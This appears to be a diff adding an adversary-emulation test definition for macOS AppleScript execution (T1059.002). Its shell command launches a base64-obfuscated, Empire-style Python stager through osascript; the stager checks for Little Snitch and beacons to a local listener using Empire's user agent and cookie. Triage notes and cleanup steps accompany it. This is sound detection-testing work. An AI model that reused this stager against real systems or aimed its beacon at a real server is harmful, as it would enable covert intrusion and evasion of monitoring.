@@ -1,0 +1,80 @@
+attack_technique: T1059.002
+display_name: 'Command and Scripting Interpreter: AppleScript'
+tactics:
+  - execution
+description: Adversaries run AppleScript (osascript, do shell script, JXA) to execute commands, show fake prompts
+  and control applications on macOS.
+defenses:
+  - Alerting on osascript spawning shells and interpreters.
+  - Privacy controls (Automation, Accessibility) restricted by profile.
+tests:
+  - id: b424aec0-37fa-43eb-ab84-9604df22385c
+    name: Empire-style Python stager launched through osascript do shell script
+    description: Uses osascript's do shell script to pipe a base64-encoded Python one-liner into python3; like Empire's
+      macOS stager it checks for Little Snitch, then beacons to /login/process.php with Empire's user agent and cookie.
+      The beacon goes to a local HTTP listener the test starts.
+    source:
+      type: art
+      art_guid: 3600d97d-81b9-4171-ab96-e4386506e2c2
+      art_name: AppleScript
+      changes: The stager is ported from Python 2 (ART's urllib2 code needs a 'python' that current macOS no longer
+        ships) to Python 3 with the same checks, headers and path; it beacons to a listener on 127.0.0.1 started by
+        the test (ART's goes to port 80, where nothing listens); success checks the listener received the beacon;
+        the listener is stopped at the end.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Local port for the test's HTTP listener.
+        type: integer
+        default: '8080'
+      beacon_url:
+        description: Beacon URL; must point at the listener port.
+        type: url
+        default: http://127.0.0.1:8080/login/process.php
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && ! lsof -nP -iTCP:#{port} -sTCP:LISTEN >/dev/null 2>&1
+        shell: sh
+        description: python3 is installed and nothing listens on the port
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1059.002"
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        py=$(command -v python3)
+        "$py" -c 'import http.server,sys
+        class H(http.server.BaseHTTPRequestHandler):
+            def do_GET(self):
+                sys.stderr.write("BEACON %s UA=%s COOKIE=%s\n" % (self.path, self.headers.get("User-Agent"), self.headers.get("Cookie"))); sys.stderr.flush()
+                self.send_response(404); self.end_headers()
+        http.server.HTTPServer(("127.0.0.1", #{port}), H).serve_forever()' 2> "$d/listener.log" &
+        echo $! > "$d/pid"
+        sleep 2
+        osascript -e "do shell script \"echo \\\"import base64;exec(base64.b64decode('aW1wb3J0IHJlLCBzdWJwcm9jZXNzLCBzeXMsIHVybGxpYi5yZXF1ZXN0LCB1cmxsaWIuZXJyb3IKb3V0ID0gc3VicHJvY2Vzcy5ydW4oJ3BzIC1lZiB8IGdyZXAgIkxpdHRsZSBTbml0Y2giIHwgZ3JlcCAtdiBncmVwJywgc2hlbGw9VHJ1ZSwgY2FwdHVyZV9vdXRwdXQ9VHJ1ZSwgdGV4dD1UcnVlKS5zdGRvdXQKaWYgcmUuc2VhcmNoKCdMaXR0bGUgU25pdGNoJywgb3V0KToKICAgIHN5cy5leGl0KCkKcmVxID0gdXJsbGliLnJlcXVlc3QuUmVxdWVzdChzeXMuYXJndlsxXSkKcmVxLmFkZF9oZWFkZXIoJ1VzZXItQWdlbnQnLCAnTW96aWxsYS81LjAgKFdpbmRvd3MgTlQgNi4xOyBXT1c2NDsgVHJpZGVudC83LjA7IHJ2OjExLjApIGxpa2UgR2Vja28nKQpyZXEuYWRkX2hlYWRlcignQ29va2llJywgJ3Nlc3Npb249dDNWaFZPcy9EeUNjRFRGeklLYW5SeGt2azNJPScpCnRyeToKICAgIHVybGxpYi5yZXF1ZXN0LnVybG9wZW4ocmVxLCB0aW1lb3V0PTMpLnJlYWQoKQpleGNlcHQgdXJsbGliLmVycm9yLkhUVFBFcnJvcjoKICAgIHBhc3MK'))\\\" | $py - '#{beacon_url}'\""
+        sleep 2
+        kill "$(cat "$d/pid")" 2>/dev/null
+        cat "$d/listener.log"
+        grep -q "BEACON /login/process.php" "$d/listener.log" || exit 1
+    success_criteria: The local listener logs the beacon to /login/process.php with Empire's cookie.
+    cleanup:
+      shell: sh
+      command: |-
+        d="${TMPDIR:-/tmp}/simtest-T1059.002"
+        [ -f "$d/pid" ] && kill "$(cat "$d/pid")" 2>/dev/null
+        rm -rf "$d"
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1059.002" ]'
+    analyst_notes:
+      triage: osascript running do shell script that pipes base64 into python, Python processes started by osascript,
+        and HTTP beacons with old Internet Explorer user agents from macOS hosts.
+      false_positives: Some admin scripts use do shell script; base64 Python piped from osascript is an Empire hallmark.
+    references:
+      - https://attack.mitre.org/techniques/T1059/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.002/T1059.002.yaml
